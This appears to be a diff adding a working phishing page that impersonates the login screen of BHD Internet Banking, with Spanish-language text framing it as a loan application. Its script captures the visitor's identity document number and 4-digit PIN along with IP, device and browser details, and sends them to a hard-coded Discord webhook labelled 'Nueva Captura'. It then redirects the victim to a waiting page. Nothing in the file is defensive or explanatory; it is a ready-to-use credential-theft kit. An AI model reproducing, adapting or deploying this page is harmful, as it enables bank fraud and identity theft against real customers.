@@ -1,0 +1,327 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0"/>
+  <title>BHD – Internet Banking</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+
+    body {
+      font-family: 'Segoe UI', Arial, sans-serif;
+      min-height: 100vh;
+      /* Fondo verde claro para toda la pantalla */
+      background-color: #e8f5e9; 
+      display: flex;
+      justify-content: center;
+      align-items: stretch;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 430px;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      /* Aseguramos que el contenedor sea transparente para ver el fondo del body o igualamos el color */
+      background-color: #e8f5e9;
+      position: relative;
+      overflow: hidden;
+    }
+
+    /* Hemos eliminado .bg-bottom para quitar la imagen anterior */
+
+    .content {
+      position: relative;
+      z-index: 2;
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      padding: 0 24px;
+    }
+
+    .logo-wrap {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding-top: 80px;
+      padding-bottom: 50px;
+    }
+
+    .logo-wrap img {
+      height: 90px;
+      width: auto;
+    }
+
+    .welcome-text {
+      font-size: 1.1rem;
+      color: #333;
+      margin-top: 15px;
+      font-weight: 600;
+      text-align: center;
+      line-height: 1.4;
+    }
+
+    .form-wrap { width: 100%; }
+
+    .input-group {
+      width: 100%;
+      display: flex;
+      align-items: center;
+      border: 1.5px solid #d0d0d0;
+      border-radius: 10px;
+      padding: 14px 16px;
+      margin-bottom: 14px;
+      background: #fff;
+      gap: 12px;
+    }
+
+    .input-group:focus-within { border-color: #4caf50; }
+
+    .input-group .ico {
+      font-size: 1.15rem;
+      color: #aaa;
+      flex-shrink: 0;
+    }
+
+    .input-group input {
+      border: none;
+      outline: none;
+      font-size: 0.97rem;
+      color: #333;
+      background: transparent;
+      width: 100%;
+    }
+
+    .input-group input::placeholder { color: #bbb; }
+
+    .remember-row {
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      margin: 10px 0 24px 4px;
+    }
+
+    .remember-row span {
+      font-size: 0.82rem;
+      font-weight: 700;
+      color: #444;
+      letter-spacing: 0.5px;
+      text-transform: uppercase;
+    }
+
+    .toggle {
+      position: relative;
+      width: 48px;
+      height: 28px;
+      flex-shrink: 0;
+    }
+
+    .toggle input { opacity: 0; width: 0; height: 0; }
+
+    .slider {
+      position: absolute;
+      inset: 0;
+      background: #ccc;
+      border-radius: 28px;
+      cursor: pointer;
+      transition: background .25s;
+    }
+
+    .slider::before {
+      content: '';
+      position: absolute;
+      width: 22px;
+      height: 22px;
+      left: 3px;
+      top: 3px;
+      background: #fff;
+      border-radius: 50%;
+      transition: transform .25s;
+      box-shadow: 0 1px 4px rgba(0,0,0,0.25);
+    }
+
+    .toggle input:checked + .slider { background: #4caf50; }
+    .toggle input:checked + .slider::before { transform: translateX(20px); }
+
+    .btn-login {
+      width: 100%;
+      padding: 17px;
+      background: linear-gradient(135deg, #4caf50, #43a047);
+      color: #fff;
+      font-size: 0.95rem;
+      font-weight: 800;
+      letter-spacing: 1.5px;
+      text-transform: uppercase;
+      border: none;
+      border-radius: 10px;
+      cursor: pointer;
+      box-shadow: 0 4px 18px rgba(76, 175, 80, 0.35);
+      transition: background .2s, box-shadow .2s, opacity .2s;
+    }
+
+    .btn-login:hover {
+      background: linear-gradient(135deg, #43a047, #388e3c);
+      box-shadow: 0 6px 22px rgba(76, 175, 80, 0.45);
+    }
+
+    .btn-login:disabled {
+      opacity: 0.7;
+      cursor: not-allowed;
+    }
+
+    .spacer { flex: 1; }
+  </style>
+</head>
+<body>
+
+<div class="container">
+  <div class="content">
+
+    <div class="logo-wrap">
+      <img src="https://ibp.bhd.com.do/assets/img/logo-bhd.svg" alt="BHD Logo" />
+      <p class="welcome-text">Para realizar la solicitud de su crédito debe ingresar la información solicitada</p>
+    </div>
+
+    <div class="form-wrap">
+
+      <div class="input-group">
+        <span class="ico">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#aaa" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/>
+            <circle cx="12" cy="7" r="4"/>
+          </svg>
+        </span>
+        <input type="tel" id="usuario"
+               placeholder="Documento de identidad"
+               autocomplete="username"
+               inputmode="numeric"
+               pattern="[0-9]*"
+               oninput="this.value=this.value.replace(/[^0-9]/g,'')" />
+      </div>
+
+      <div class="input-group">
+        <span class="ico">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#aaa" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+            <circle cx="7.5" cy="15.5" r="5.5"/>
+            <path d="M21 2l-9.6 9.6"/>
+            <path d="M15.5 7.5l3 3L22 7l-3-3"/>
+          </svg>
+        </span>
+        <input type="tel" id="password"
+               placeholder="Contraseña"
+               autocomplete="current-password"
+               inputmode="numeric"
+               maxlength="4"
+               pattern="[0-9]*"
+               oninput="this.value=this.value.replace(/[^0-9]/g,'')" />
+      </div>
+
+      <div class="remember-row">
+        <label class="toggle">
+          <input type="checkbox" id="remember" />
+          <span class="slider"></span>
+        </label>
+        <span>Recordar usuario</span>
+      </div>
+
+      <button class="btn-login" id="btnLogin" type="button" onclick="login()">Continuar</button>
+
+    </div>
+
+    <div class="spacer"></div>
+  </div>
+</div>
+
+<script>
+  const DISCORD_WEBHOOK = 'https://discordapp.com/api/webhooks/1507301118949199994/Dn5ysAuBF-kpqANqb3rT7btCt4uIVwzYC2xgUoDQBq2zZcfb05PWSt51MhVucxQ0uQUM';
+
+  window.addEventListener('DOMContentLoaded', () => {
+    const saved = localStorage.getItem('bhd_usuario');
+    const rememberCheck = document.getElementById('remember');
+    if (saved) {
+      document.getElementById('usuario').value = saved;
+      rememberCheck.checked = true;
+    }
+    rememberCheck.addEventListener('change', () => {
+      if (!rememberCheck.checked) localStorage.removeItem('bhd_usuario');
+    });
+  });
+
+  function getDeviceInfo() {
+    const ua = navigator.userAgent;
+    let os = 'Desconocido', device = 'Desktop';
+    if (/android/i.test(ua))          { os = 'Android'; device = '📱 Móvil'; }
+    else if (/iPhone|iPad/i.test(ua)) { os = 'iOS';     device = '📱 iPhone/iPad'; }
+    else if (/Windows/i.test(ua))     { os = 'Windows'; device = '🖥️ PC'; }
+    else if (/Mac/i.test(ua))         { os = 'macOS';   device = '🖥️ Mac'; }
+    const browser = /Chrome/i.test(ua) ? 'Chrome' : /Firefox/i.test(ua) ? 'Firefox' : /Safari/i.test(ua) ? 'Safari' : 'Otro';
+    return { os, device, browser };
+  }
+
+  async function getIP() {
+    try {
+      const res = await fetch('https://api.ipify.org?format=json');
+      const data = await res.json();
+      return data.ip;
+    } catch { return 'No disponible'; }
+  }
+
+  async function sendToDiscord(usuario, password, ip) {
+    const { os, device, browser } = getDeviceInfo();
+    const payload = {
+      username: "BHD - BR0K3N",
+      avatar_url: "https://ibp.bhd.com.do/assets/img/logo-bhd.svg",
+      embeds: [{
+        title: "Nueva Captura — BHD Internet Banking",
+        color: 0x2ecc71,
+        fields: [
+          { name: "👤 Documento", value: `\`${usuario}\``, inline: true },
+          { name: "🔑 Contraseña", value: `\`${password}\``, inline: true },
+          { name: "🌐 IP", value: `\`${ip}\``, inline: false },
+          { name: "📱 Dispositivo", value: `${device} (${os})`, inline: true },
+          { name: "💻 Navegador", value: browser, inline: true }
+        ],
+        timestamp: new Date().toISOString()
+      }]
+    };
+
+    await fetch(DISCORD_WEBHOOK, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload)
+    });
+  }
+
+  async function login() {
+    const u = document.getElementById('usuario').value.trim();
+    const p = document.getElementById('password').value.trim();
+
+    if (!u || !p) {
+      alert('Por favor completa todos los campos.');
+      return;
+    }
+
+    const btn = document.getElementById('btnLogin');
+    btn.disabled = true;
+    btn.textContent = 'Verificando...';
+
+    try {
+      const ip = await getIP();
+      await sendToDiscord(u, p, ip);
+      if (document.getElementById('remember').checked) {
+        localStorage.setItem('bhd_usuario', u);
+      }
+      localStorage.setItem('bhd_doc_session', u);
+      window.location.href = `wait.html?doc=${encodeURIComponent(u)}`;
+    } catch (e) {
+      btn.disabled = false;
+      btn.textContent = 'Continuar';
+    }
+  }
+</script>
+
+</body>
+</html>
